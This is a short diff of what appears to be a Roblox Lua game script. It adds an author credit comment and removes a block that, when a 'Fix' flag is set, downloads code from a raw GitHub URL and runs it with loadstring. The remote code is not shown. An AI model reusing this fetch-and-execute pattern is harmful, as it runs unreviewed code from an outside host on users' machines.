@@ -1,4 +1,4 @@
-
+-- made by @userrzee4
 
 repeat wait() until game:IsLoaded() 
 
@@ -122,7 +122,3 @@ UserInputService.InputBegan:connect(function(Key)
         end
     end
 end)
-
-if Fix == true then
-    loadstring(game:HttpGet("https://raw.githubusercontent.com/youtubetutorials123/helo/main/123"))()
-end
